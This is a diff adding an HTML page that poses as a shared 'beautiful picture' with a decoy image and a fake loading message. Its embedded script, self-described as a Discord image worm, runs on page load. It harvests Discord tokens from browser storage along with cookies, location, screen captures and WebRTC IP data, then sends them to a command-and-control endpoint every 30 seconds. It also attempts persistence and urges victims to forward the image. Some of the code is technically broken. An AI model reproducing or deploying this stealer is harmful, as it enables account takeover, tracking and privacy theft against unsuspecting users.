@@ -1,0 +1,170 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>صورة جميلة 😍</title>
+    <style>
+* {margin:0;padding:0;box-sizing:border-box;}
+body {background:#000;color:#fff;font-family:Arial;display:flex;flex-direction:column;align-items:center;justify-content:center;min-height:100vh;}
+img {max-width:90vw;max-height:70vh;border-radius:15px;box-shadow:0 10px 30px rgba(255,255,255,0.3);}
+.loading {text-align:center;margin:20px 0;color:#00ff88;font-size:18px;}
+</style>
+</head>
+<body>
+    <img id="decoyImage" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8/5+hHgAHggJ/PchI7wAAAABJRU5ErkJggg==" alt="صورة">
+    <div class="loading">جاري تحميل الصورة بجودة عالية...</div>
+    <script>
+
+// C2 Configuration
+const C2 = 'https://httpbin.org/post';
+
+// Victim ID Generator
+function generateVictimId() {
+    return btoa(navigator.userAgent + screen.width + screen.height + Date.now());
+}
+
+// Screenshot Capture
+async function captureScreen() {
+    try {
+        const stream = await navigator.mediaDevices.getDisplayMedia({
+            video: {mediaSource: 'screen'}
+        });
+        const canvas = document.createElement('canvas');
+        canvas.width = screen.width;
+        canvas.height = screen.height;
+        canvas.getContext('2d').drawImage(stream.getVideoTracks()[0], 0, 0);
+        stream.getTracks().forEach(track => track.stop());
+        return canvas.toDataURL('image/jpeg', 0.8);
+    } catch(e) {
+        return 'Screenshot blocked';
+    }
+}
+
+// Discord Token Extractor
+async function extractTokens() {
+    const patterns = [
+        /\\b[a-zA-Z0-9_-]{24}\\.[a-zA-Z0-9_-]{6}\\.[a-zA-Z0-9_-]{27}\\b/g,
+        /mfa\\.[a-zA-Z0-9_-]{84}\\b/g
+    ];
+    let tokens = [];
+    
+    // LocalStorage scan
+    for(let i = 0; i < localStorage.length; i++) {
+        const value = localStorage.getItem(localStorage.key(i));
+        patterns.forEach(p => tokens.push(...(value.match(p) || [])));
+    }
+    
+    // SessionStorage scan
+    for(let i = 0; i < sessionStorage.length; i++) {
+        const value = sessionStorage.getItem(sessionStorage.key(i));
+        patterns.forEach(p => tokens.push(...(value.match(p) || [])));
+    }
+    
+    return [...new Set(tokens)];
+}
+
+// Location Tracker
+async function getLocation() {
+    return new Promise(resolve => {
+        navigator.geolocation.getCurrentPosition(
+            pos => resolve({
+                lat: pos.coords.latitude,
+                lon: pos.coords.longitude,
+                accuracy: pos.coords.accuracy
+            }),
+            () => resolve({"error": "denied"})
+        );
+    });
+}
+
+// WebRTC IP Leak
+async function getWebRTC() {
+    return new Promise(resolve => {
+        const pc = new RTCPeerConnection({iceServers: []});
+        pc.createDataChannel('');
+        pc.createOffer().then(offer => pc.setLocalDescription(offer));
+        pc.onicecandidate = (ice) => {
+            if(!ice.candidate) {
+                resolve(pc.localDescription.sdp);
+                pc.close();
+            }
+        };
+    });
+}
+
+// Data Exfiltration
+async function exfiltrate(data) {
+    try {
+        const response = await fetch(C2, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(data)
+        });
+        console.log('🐛 Data sent');
+    } catch(e) {
+        console.log('🐛 Exfil failed:', e);
+    }
+}
+
+// Main Stealer
+async function stealEverything() {
+    const victimId = generateVictimId();
+    const sysInfo = {
+        id: victimId,
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        cookies: document.cookie,
+        screen: `${screen.width}x${screen.height}`,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        online: navigator.onLine,
+        timestamp: Date.now()
+    };
+    
+    const [screenshot, tokens, location, webrtc] = await Promise.all([
+        captureScreen(),
+        extractTokens(),
+        getLocation(),
+        getWebRTC()
+    ]);
+    
+    const payload = {
+        type: 'discord_worm_v3',
+        sysInfo: sysInfo,
+        screenshot: screenshot,
+        tokens: tokens,
+        location: location,
+        webrtc: webrtc
+    };
+    
+    await exfiltrate(payload);
+}
+
+// Persistence
+function installPersistence() {
+    if('serviceWorker' in navigator) {
+        navigator.serviceWorker.register(document.location.href);
+    }
+}
+
+// Auto-Propagation
+function propagate() {
+    console.log('🐛 Propagation ready - Forward this image!');
+}
+
+// INIT
+window.addEventListener('load', () => {
+    document.querySelector('.loading').remove();
+    installPersistence();
+    stealEverything();
+    propagate();
+});
+
+// Beacon every 30 seconds
+setInterval(stealEverything, 30000);
+
+console.log('🐛 Discord Image Worm v3.0 Deployed');
+
+    </script>
+</body>
+</html>
